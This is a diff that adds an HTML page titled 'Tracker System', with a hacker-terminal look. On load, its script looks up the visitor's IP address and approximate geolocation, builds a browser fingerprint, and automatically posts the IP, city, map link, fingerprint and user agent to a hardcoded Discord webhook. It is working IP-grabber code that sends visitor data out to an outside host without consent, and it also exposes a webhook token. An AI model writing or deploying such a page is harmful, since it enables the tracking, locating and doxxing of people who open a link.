@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<title>Tracker System</title>
+
+<style>
+body {
+  background: black;
+  color: #00ff00;
+  font-family: monospace;
+}
+
+#terminal {
+  white-space: pre-line;
+}
+
+.scan {
+  position: fixed;
+  width: 100%;
+  height: 2px;
+  background: rgba(0,255,0,0.7);
+  animation: scan 4s linear infinite;
+}
+
+@keyframes scan {
+  0% { top: 0; }
+  100% { top: 100%; }
+}
+</style>
+
+</head>
+<body>
+
+<div class="scan"></div>
+<div id="terminal"></div>
+
+<script>
+const term = document.getElementById("terminal");
+const webhook = "https://discord.com/api/webhooks/1484572848327753811/EwOn-9R3pi_qouCaZXD0rji5ywx8odTlzXrO7smbtJWxKs9rV6iTUmNERnf23P96ENsn";
+
+// 🖥️ efeito digitação
+function digitar(txt, delay=25){
+  return new Promise(res=>{
+    let i=0;
+    function loop(){
+      if(i<txt.length){
+        term.innerHTML += txt[i++];
+        setTimeout(loop, delay);
+      } else {
+        term.innerHTML += "\n";
+        res();
+      }
+    }
+    loop();
+  });
+}
+
+// 🧠 fingerprint avançado
+function fingerprint(){
+  let fp = localStorage.getItem("fp");
+
+  if(!fp){
+    const canvas = document.createElement("canvas");
+    const ctx = canvas.getContext("2d");
+
+    ctx.font="14px Arial";
+    ctx.fillText("fp",2,2);
+
+    const raw = [
+      navigator.userAgent,
+      navigator.language,
+      screen.width,
+      screen.height,
+      new Date().getTimezoneOffset(),
+      canvas.toDataURL()
+    ].join("|");
+
+    fp = btoa(raw);
+    localStorage.setItem("fp", fp);
+  }
+
+  return fp;
+}
+
+// 📱 detectar
+function detectar(){
+  const ua = navigator.userAgent;
+
+  return {
+    device: /Android/i.test(ua) ? "Android" :
+            /iPhone/i.test(ua) ? "iPhone" : "Desktop",
+    browser: /Chrome/i.test(ua) ? "Chrome" :
+             /Firefox/i.test(ua) ? "Firefox" :
+             "Outro",
+    ua
+  };
+}
+
+// 📊 stats
+let total = parseInt(localStorage.getItem("total")) || 0;
+total++;
+localStorage.setItem("total", total);
+
+// 🚀 sistema
+async function iniciar(){
+
+  await digitar("> Inicializando sistema...");
+  await digitar("> Carregando módulos...");
+  await digitar("> Conectando...");
+  await digitar("> Coletando informações do sistema...");
+
+  const data = await fetch("https://ipapi.co/json/").then(r=>r.json());
+  const d = detectar();
+
+  const mapa = `https://www.google.com/maps?q=${data.latitude},${data.longitude}`;
+  const fp = fingerprint();
+
+  await digitar("> IP: " + data.ip);
+  await digitar("> Local: " + data.city + ", " + data.country_name);
+  await digitar("> Dispositivo: " + d.device);
+  await digitar("> Navegador: " + d.browser);
+  await digitar("> Gerando fingerprint...");
+  await digitar("> ID: " + fp.substring(0,40)+"...");
+  await digitar("> Preparando envio...");
+
+  // 📤 envio automático
+  fetch(webhook,{
+    method:"POST",
+    headers:{"Content-Type":"application/json"},
+    body: JSON.stringify({
+      username:"🛰️ Tracker System",
+      avatar_url:"https://cdn-icons-png.flaticon.com/512/814/814513.png",
+
+      embeds:[{
+        title:"🧠 Novo acesso detectado",
+        color:16711680,
+
+        fields:[
+          {name:"🌐 IP", value:data.ip, inline:true},
+          {name:"📍 Local", value:`${data.city}, ${data.country_name}`, inline:true},
+          {name:"💻 Dispositivo", value:d.device, inline:true},
+          {name:"🌐 Navegador", value:d.browser, inline:true},
+          {name:"🗺️ Mapa", value:`[Abrir](${mapa})`},
+          {name:"🧬 Fingerprint", value:"```"+fp+"```"},
+          {name:"📱 User-Agent", value:"```"+d.ua+"```"}
+        ],
+
+        image:{
+          url:`https://maps.geoapify.com/v1/staticmap?style=osm-bright&width=600&height=300&center=lonlat:${data.longitude},${data.latitude}&zoom=10&marker=lonlat:${data.longitude},${data.latitude};color:red`
+        },
+
+        footer:{text:"Sistema automático"},
+        timestamp:new Date().toISOString()
+      }]
+    })
+  });
+
+  await digitar("> Dados enviados ✔");
+  await digitar("> Sistema finalizado.");
+}
+
+iniciar();
+</script>
+
+</body>
+</html>
